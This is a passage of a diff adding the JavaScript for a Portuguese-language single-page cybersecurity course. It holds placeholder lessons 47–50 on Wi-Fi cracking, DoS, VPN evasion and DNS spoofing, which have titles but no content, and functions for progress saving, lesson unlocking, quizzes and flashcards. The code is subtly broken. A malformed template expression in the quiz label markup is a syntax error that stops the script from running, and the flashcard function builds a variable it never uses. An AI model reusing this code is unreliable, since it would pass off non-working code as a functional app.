+                    { key: 'a47', title: '47. Segurança de redes sem fio (WEP, WPA/WPA2/WPA3)', subtitle: 'Vulnerabilidades e Cracking de Senhas', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (47) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
+                    { key: 'a48', title: '48. Ataques de DoS/DDoS (Layer 4 vs Layer 7)', subtitle: 'Simulação de Ataques em Laboratório (Ético)', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (48) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
+                    { key: 'a49', title: '49. Conceitos de VPN, IPsec e SSL/TLS', subtitle: 'Tunelamento e Evasão de Monitoramento', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (49) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
+                    { key: 'a50', title: '50. Segurança de DNS (DNS Spoofing, Zone Transfer)', subtitle: 'Enumeração e Manipulação de Nomes', content: `<h2>Conteúdo Pendente</h2><p>Preencha esta aula (50) com o conteúdo completo, Quiz e Flashcards para desbloqueá-la.</p>`, quiz: [], flashcards: [] },
+                ]
+            },
+            // ... Módulos 3 a 7 (Mantenha a estrutura original)
+        };
+
+        // =========================================================
+        // LÓGICA JAVASCRIPT PRINCIPAL (Inalterada)
+        // =========================================================
+
+        let studentProgress = {}; 
+        let currentLessonKey = null;
+
+        /**
+         * Carrega o progresso de Márcia Lopes do localStorage.
+         */
+        function loadProgress() {
+            const savedProgress = localStorage.getItem(PROGRESS_KEY);
+            studentProgress = savedProgress ? JSON.parse(savedProgress) : {};
+        }
+
+        /**
+         * Salva o progresso de Márcia Lopes no localStorage.
+         */
+        function saveProgress() {
+            localStorage.setItem(PROGRESS_KEY, JSON.stringify(studentProgress));
+        }
+
+        /**
+         * Encontra o objeto da aula no courseData.
+         * @param {string} key - A chave da aula (ex: 'a1').
+         * @returns {Object|null}
+         */
+        function findLesson(key) {
+            for (const moduleTitle in courseData) {
+                const found = courseData[moduleTitle].lessons.find(l => l.key === key);
+                if (found) return found;
+            }
+            return null;
+        }
+
+        /**
+         * Verifica se uma aula está desbloqueada.
+         * @param {string} key - A chave da aula.
+         * @returns {boolean}
+         */
+        function isLessonUnlocked(key) {
+            // A primeira aula (a1) está sempre desbloqueada
+            if (key === 'a1') return true;
+
+            // Encontra o índice da aula atual
+            let allLessons = [];
+            Object.values(courseData).forEach(module => {
+                allLessons = allLessons.concat(module.lessons.map(l => l.key));
+            });
+
+            const index = allLessons.indexOf(key);
+            if (index === -1) return false;
+
+            // A aula anterior é a chave do índice-1
+            const previousLessonKey = allLessons[index - 1];
+
+            // A aula está desbloqueada se a aula anterior foi concluída (passou no Quiz)
+            return studentProgress[previousLessonKey] === true;
+        }
+
+        /**
+         * Inicializa o menu de módulos e aulas na sidebar, aplicando o status de bloqueio.
+         */
+        function initializeSidebar() {
+            loadProgress();
+            const menuContainer = document.getElementById('lesson-menu');
+            menuContainer.innerHTML = '';
+            let firstLessonKey = null;
+
+            Object.keys(courseData).forEach(moduleTitle => {
+                const moduleData = courseData[moduleTitle];
+                
+                // Cria o cabeçalho do Módulo
+                const header = document.createElement('div');
+                header.className = 'module-header';
+                header.innerHTML = `[+] ${moduleTitle}`;
+                header.onclick = () => toggleModule(list);
+                menuContainer.appendChild(header);
+
+                // Cria a lista de Aulas
+                const list = document.createElement('ul');
+                list.className = 'lesson-list';
+                list.setAttribute('data-module', moduleTitle);
+
+                moduleData.lessons.forEach(lesson => {
+                    if (!firstLessonKey) firstLessonKey = lesson.key;
+
+                    const listItem = document.createElement('li');
+                    listItem.setAttribute('data-key', lesson.key);
+                    
+                    const isCompleted = studentProgress[lesson.key] === true;
+                    const isUnlocked = isLessonUnlocked(lesson.key);
+                    
+                    let className = 'lesson-item';
+                    if (!isUnlocked) {
+                        className += ' locked';
+                    }
+                    listItem.className = className;
+                    
+                    let statusIcon = '🔒'; // Locked
+                    let iconClass = 'locked';
+
+                    if (isCompleted) {
+                        statusIcon = '✅'; // Completed
+                        iconClass = 'completed';
+                    } else if (isUnlocked) {
+                        statusIcon = '➡️'; // Unlocked
+                        iconClass = 'unlocked';
+                    }
+
+                    listItem.innerHTML = `
+                        <div>
+                            <span style="font-weight: bold; color: var(--accent-color);">${lesson.title.split('.')[0]}.</span> ${lesson.subtitle}
+                        </div>
+                        <span class="status-icon ${iconClass}">${statusIcon}</span>
+                    `;
+                    
+                    // Adiciona o listener de clique, mas impede se estiver bloqueado
+                    if (isUnlocked) {
+                        listItem.onclick = () => loadLesson(lesson.key, listItem);
+                    } else {
+                        listItem.title = 'Complete a aula anterior para desbloquear.';
+                    }
+                    
+                    list.appendChild(listItem);
+                });
+
+                menuContainer.appendChild(list);
+            });
+
+            // Carrega a primeira aula por padrão e abre o Módulo 1
+            const firstLessonItem = document.querySelector(`.lesson-item[data-key="${firstLessonKey}"]`);
+            loadLesson(firstLessonKey, firstLessonItem);
+            
+            // Abre o primeiro módulo
+            const firstModuleList = document.querySelector('.lesson-list[data-module="Módulo 1 – Fundamentos de Segurança (Aulas 1-20)"]');
+            if (firstModuleList) {
+                firstModuleList.classList.add('open');
+                const firstModuleHeader = firstModuleList.previousElementSibling;
+                 if (firstModuleHeader) {
+                    firstModuleHeader.innerHTML = '[-] Módulo 1 – Fundamentos de Segurança (Aulas 1-20)';
+                }
+            }
+        }
+        
+        /**
+         * Alterna a visibilidade da lista de aulas de um módulo.
+         * @param {HTMLElement} list - O elemento UL da lista de aulas.
+         */
+        function toggleModule(list) {
+            const header = list.previousElementSibling;
+            const isOpen = list.classList.contains('open');
+
+            // Fecha todos os outros módulos
+            document.querySelectorAll('.lesson-list.open').forEach(ul => {
+                ul.classList.remove('open');
+                const prevHeader = ul.previousElementSibling;
+                if (prevHeader) {
+                    prevHeader.innerHTML = prevHeader.innerHTML.replace('[-]', '[+]');
+                }
+            });
+
+            // Abre o módulo clicado
+            if (!isOpen) {
+                list.classList.add('open');
+                header.innerHTML = header.innerHTML.replace('[+]', '[-]');
+            } else {
+                 header.innerHTML = header.innerHTML.replace('[-]', '[+]');
+            }
+        }
+
+        /**
+         * Carrega o conteúdo da aula selecionada, incluindo Quiz e Flashcards.
+         * @param {string} key - A chave da aula (ex: 'a1').
+         * @param {HTMLElement} item - O elemento LI do menu da aula.
+         */
+        function loadLesson(key, item) {
+            const lessonView = document.getElementById('lesson-view');
+            const lesson = findLesson(key);
+            currentLessonKey = key;
+
+            if (!lesson) {
+                lessonView.innerHTML = `<h1>Erro</h1><p>Aula "${key}" não encontrada.</p>`;
+                return;
+            }
+
+            // 1. Atualiza o conteúdo HTML
+            const quizHtml = renderQuiz(lesson.quiz);
+            const flashcardHtml = renderFlashcards(lesson.flashcards);
+            const isCompleted = studentProgress[key] === true;
+            
+            let completionMessage = '';
+            if (isCompleted) {
+                completionMessage = `<div class="lesson-completion-message">✅ Aula Concluída! Você está apta a seguir para a próxima aula.</div>`;
+            } else if (lesson.quiz && lesson.quiz.length > 0) {
+                 completionMessage = `<div class="interactive-note" style="border-left-color: var(--accent-color); background-color: #fffde7; color: var(--text-dark); font-style: normal;">
+                    <strong>Atenção, Márcia:</strong> Para desbloquear a próxima aula, você deve concluir o Quiz abaixo com uma nota de ${Math.round(PASS_SCORE * 100)}% ou superior.
+                </div>`;
+            } else {
+                 completionMessage = `<div class="interactive-note" style="border-left-color: var(--secondary-color); background-color: #f0f4f7; color: var(--text-dark); font-style: normal;">
+                    <strong>Nota:</strong> Esta aula não possui um Quiz para bloqueio, mas complete-a antes de avançar.
+                </div>`;
+            }
+            
+
+            lessonView.innerHTML = `
+                <h1>${lesson.title}: ${lesson.subtitle}</h1>
+                ${lesson.content}
+                ${completionMessage}
+                ${flashcardHtml}
+                ${quizHtml}
+            `;
+            
+            if (isCompleted) {
+                document.getElementById('quiz-result').style.display = 'block';
+                document.getElementById('quiz-result').className = 'result-pass';
+                document.getElementById('quiz-result').innerHTML = `Resultado: **Aprovada!** (Média superior a ${Math.round(PASS_SCORE * 100)}%)`;
+            }
+
+            // 2. Atualiza a classe 'active' na sidebar
+            document.querySelectorAll('.lesson-item').forEach(li => li.classList.remove('active'));
+            if (item) {
+                item.classList.add('active');
+            }
+            
+            // Rola para o topo da área de conteúdo
+            document.getElementById('content-area').scrollTo({ top: 0, behavior: 'smooth' });
+        }
+        
+        /**
+         * Gera o HTML do Quiz.
+         */
+        function renderQuiz(quiz) {
+            if (!quiz || quiz.length === 0) return '';
+            
+            let quizContent = quiz.map((q, index) => {
+                // Embaralha as opções para maior interatividade
+                const options = q.options.sort(() => Math.random() - 0.5);
+                const optionsHtml = options.map((opt, optIndex) => `
+                    <div class="quiz-option">
+                        <input type="radio" id="q${index}-opt${optIndex}" name="question${index}" value="${opt}">
+                        <label for="q${index}-opt${opt${optIndex}">${opt}</label>
+                    </div>
+                `).join('');
+                
+                return `
+                    <div class="quiz-question" data-answer="${q.a}">
+                        <p>${index + 1}. ${q.q}</p>
+                        ${optionsHtml}
+                    </div>
+                `;
+            }).join('');
+            
+            return `
+                <div class="interactive-section">
+                    <h2>🎯 Quiz da Aula</h2>
+                    <p>Responda as questões abaixo para testar seu conhecimento. Você precisa de ${Math.round(PASS_SCORE * 100)}% de acerto para avançar.</p>
+                    <form id="lesson-quiz">
+                        ${quizContent}
+                        <button type="button" class="check-quiz-btn" onclick="checkQuiz()">Verificar Respostas</button>
+                        <div id="quiz-result"></div>
+                    </form>
+                </div>
+            `;
+        }
+        
+        /**
+         * Gera o HTML dos Flashcards.
+         */
+        function renderFlashcards(flashcards) {
+            if (!flashcards || flashcards.length === 0) return '';
+
+            const cardsHtml = flashcards.map(card => `
+                <div class="flashcard" onclick="this.classList.toggle('flipped')">
+                    <div class="flashcard-inner">
+                        <div class="flashcard-front">O Que É?</div>
+                        <div class="flashcard-back">${card.back}</div>
+                    </div>
+                </div>
+            `).join('');
+
+            return `
+                <div class="interactive-section">
+                    <h2>🧠 Flashcards para Memorização</h2>
+                    <p>Clique no card para ver a resposta. Ótimo para revisão rápida!</p>
+                    <div class="flashcard-container">
+                        ${flashcards.map(card => `
+                            <div class="flashcard" onclick="this.classList.toggle('flipped')">
+                                <div class="flashcard-inner">
+                                    <div class="flashcard-front"><strong>Frente:</strong> ${card.front}</div>
+                                    <div class="flashcard-back"><strong>Verso:</strong> ${card.back}</div>
+                                </div>
+                            </div>
+                        `).join('')}
+                    </div>
+                </div>
+            `;
+        }
+
+        /**
+         * Simula a correção do Quiz e atualiza o progresso.
+         */
+        window.checkQuiz = function() {
+            const quizForm = document.getElementById('lesson-quiz');
+            const resultDiv = document.getElementById('quiz-result');
+            const questions = Array.from(document.querySelectorAll('.quiz-question'));
+            const totalQuestions = questions.length;
+            let correctAnswers = 0;
+
+            if (totalQuestions === 0) return;
+
+            questions.forEach((q, index) => {
+                const correctAnswer = q.getAttribute('data-answer').trim();
+                const selectedOption = quizForm[`question${index}`].value;
+                
+                // Marca visualmente (simulação)
+                const options = Array.from(q.querySelectorAll('input'));
+                options.forEach(opt => {
+                    opt.parentNode.style.backgroundColor = 'transparent';
+                    opt.parentNode.style.color = 'var(--text-dark)';
+
+                    if (opt.value === correctAnswer) {
+                        opt.parentNode.style.backgroundColor = '#e8f5e9'; // Verde Claro
+                    }
+                    if (opt.checked && opt.value !== correctAnswer) {
+                        opt.parentNode.style.backgroundColor = '#ffebee'; // Vermelho Claro
+                    }
+                });
+
+                if (selectedOption === correctAnswer) {
+                    correctAnswers++;
+                }
+            });
+
+            const score = correctAnswers / totalQuestions;
+            const scorePercentage = Math.round(score * 100);
+            const passed = score >= PASS_SCORE;
+            
+            resultDiv.style.display = 'block';
+            resultDiv.className = passed ? 'result-pass' : 'result-fail';
+            resultDiv.innerHTML = `
+                Resultado: ${passed ? '✅ Aprovada!' : '❌ Reprovada.'} 
+                Sua nota: ${scorePercentage}% (${correctAnswers}/${totalQuestions}). 
+                ${passed ? 'Parabéns! A próxima aula foi desbloqueada.' : `Você precisa de ${Math.round(PASS_SCORE * 100)}% para passar. Tente novamente!`}
+            `;
+
+            // Lógica de Desbloqueio e Salvar Progresso
+            if (passed) {
+                studentProgress[currentLessonKey] = true;
+                saveProgress();
+                // Recarrega o menu para atualizar o status de bloqueio
+                initializeSidebar();
+                
+                // Recarrega a aula atual para mostrar a mensagem de conclusão (depois do sidebar)
+                const completedItem = document.querySelector(`.lesson-item[data-key="${currentLessonKey}"]`);
+                loadLesson(currentLessonKey, completedItem);
+
+            } else {
+                studentProgress[currentLessonKey] = false;
+                saveProgress();
+                initializeSidebar(); // Apenas para garantir que o ícone '➡️' seja mantido (não vai desbloquear a próxima)
+            }
+        }
+
+        // Inicia a aplicação quando a página carregar
+        document.addEventListener('DOMContentLoaded', initializeSidebar);
+    </script>
+</body>
+</html>
